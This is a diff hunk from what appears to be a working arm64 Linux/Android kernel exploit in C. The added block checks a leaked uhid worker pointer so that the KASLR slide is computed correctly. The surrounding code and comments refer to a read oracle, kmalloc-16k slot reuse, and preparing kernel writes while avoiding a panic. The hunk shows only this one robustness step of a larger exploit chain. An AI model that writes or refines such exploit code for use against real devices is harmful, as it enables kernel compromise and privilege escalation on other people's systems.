@@ -5909,6 +5909,33 @@ int main(int argc, char **argv) {
     unsigned long long slide = worker - SYM_UHID_WORKER;
     printf("[+] worker.func = %#llx  slide = %#llx\n", worker, slide);
 
+    /*
+     * Sanity gate before any write.  KASLR slides on arm64 are 2 MB aligned,
+     * the kernel image sits in the top 2 GB, and the low 21 bits of the leaked
+     * pointer must match the profile's link-time symbol.  A bad leak here used
+     * to run all the way into the oracle, which then read nonsense (class ids
+     * like 8859702432754588857) and could end in a panic/reboot.
+     */
+    {
+        int bad = 0;
+
+        if (!SYM_UHID_WORKER) { printf("[-] slide check: empty profile symbol\n"); bad = 1; }
+        if ((slide & 0x1fffffULL) != 0) { printf("[-] slide check: not 2MB aligned: %#llx\n", slide); bad = 1; }
+        if (worker < 0xffffff8000000000ULL || worker >= 0xffffffff00000000ULL) {
+            printf("[-] slide check: worker not in kernel image range: %#llx\n", worker); bad = 1;
+        }
+        if (slide >= (1ULL << 40)) { printf("[-] slide check: out of range: %#llx\n", slide); bad = 1; }
+        if ((worker & 0x1fffffULL) != (SYM_UHID_WORKER & 0x1fffffULL)) {
+            printf("[-] slide check: low bits mismatch: worker=%#llx sym=%#llx\n",
+                   worker, SYM_UHID_WORKER); bad = 1;
+        }
+        if (bad) {
+            printf("[-] KASLR slide rejected, aborting before touching kernel state\n");
+            return 2;
+        }
+        printf("[+] slide check: aligned=yes low21=ok range=ok\n");
+    }
+
     /* Host anchor base.  The direct-map high word depends on the physical
      * 4 GB window, so both halves must come from the same slot.  kmalloc-16k
      * free slots are reused LIFO, which gives a verifiable chain:
